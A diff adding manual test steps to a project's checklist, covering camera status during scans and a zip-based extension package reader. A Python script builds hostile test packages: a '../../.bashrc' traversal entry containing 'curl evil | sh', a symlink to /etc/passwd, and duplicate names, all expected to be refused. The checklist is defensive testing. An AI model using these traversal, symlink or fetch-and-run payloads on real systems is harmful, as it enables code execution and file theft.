@@ -12,3 +12,34 @@ Every entry runs in WSL, in `~/repos/Tetera`, on the phase's branch.
 - [ ] **Broken on purpose:** in `crates/tetera-api/src/status.rs`'s `read`, pass `None` to `camera` in place of `held`, and `false` to `watch.camera` in place of `held.is_some()`; then `cargo xtask soak --minutes 3 --every 5` — expect `- **The status read a Fault,** of … reads: camera … times, first "streaming, but no frame for 2.0 s"` and `soak: FAIL`. Put the two arguments back with `git checkout crates/tetera-api/src/status.rs`.
 - [ ] With the service or `cargo run --release -p tetera-server --features cuda -- --port 8311 --data-root /tmp/p200`, the camera streaming (`curl -X POST http://127.0.0.1:8311/camera/start_streaming`), its project made (`curl -X POST -H 'Content-Type: application/json' -d '{"name": "Tonsil 3"}' http://127.0.0.1:8311/datasets/create_project`), a scan started as `crates/tetera-api/README.md`'s *Scans* shows, then, once `curl http://127.0.0.1:8311/scan/running` shows it (a pause before it starts finds no scan), `curl -X POST http://127.0.0.1:8311/scan/pause` — expect `curl http://127.0.0.1:8311/status/status` to give the camera `"level": "ok"`, `"reasons": ["held by `scan`"]` however long it stays paused; after `scan/resume` and the scan's end, `"reasons": ["streaming"]`.
 - **Result:** see the [notes](notes/P2.00-the-status-while-a-job-holds-the-camera.md#manual-test).
+
+## P2.01a: Packages: the manifest and the reader
+
+- **Prerequisites:** the phase's branch; Python 3 for its `zipfile`.
+- [ ] `cargo run --release -p tetera-ext --example tetx` — expect the package's manifest, its three entries and its SHA-256; "the same files again: the same SHA-256; a README edited: another"; then eleven hostile packages, each refused, with its guard and why: `Traversal` twice, `Link`, `Encrypted`, `Overrun` for the bomb, `Checksum`, `Duplicate`, `Entries`, `Size`, `Api`, `Platform`.
+- [ ] **Packages made with another zip writer.** In a scratch folder, write the manifest from [`crates/tetera-ext/README.md`](../../crates/tetera-ext/README.md) as `manifest.toml`, without its `permissions`, comments and `[python]` lines, and `cp /usr/lib/x86_64-linux-gnu/libz.so.1 lib/libinvert.so`. Then:
+
+  ```bash
+  python3 -I - <<'PY'
+  import zipfile
+  def pack(name, extra=None, method=zipfile.ZIP_DEFLATED, text=None):
+      with zipfile.ZipFile(name, "w", method) as z:
+          z.writestr("manifest.toml", text or open("manifest.toml").read())
+          z.write("lib/libinvert.so")
+          if extra: extra(z)
+  def link(z):
+      info = zipfile.ZipInfo("lib/passwd"); info.external_attr = 0o120777 << 16
+      z.writestr(info, "/etc/passwd")
+  pack("ok.tetx")
+  pack("link.tetx", link)
+  pack("up.tetx", lambda z: z.writestr("../../.bashrc", "curl evil | sh"))
+  pack("case.tetx", lambda z: (z.writestr("README.md", "a"), z.writestr("readme.md", "b")))
+  pack("newer.tetx", text=open("manifest.toml").read().replace('"^1"', '"^2"'))
+  pack("bz.tetx", method=zipfile.ZIP_BZIP2)
+  PY
+  for f in ok link up case newer bz; do ~/repos/Tetera/target/release/examples/tetx $f.tetx; done
+  sha256sum ok.tetx
+  ```
+
+  Expect `ok.tetx` taken, its SHA-256 the same as `sha256sum`'s; `link.tetx` refused by `Link`, `up.tetx` by `Traversal`, `case.tetx` by `Duplicate`, `newer.tetx` by `Api` ("it needs the extension API ^2, and this Tetera offers 1.0.0"), `bz.tetx` by `Method`.
+- **Result:** see the [notes](notes/P2.01a-packages-the-manifest-and-the-reader.md#manual-test).
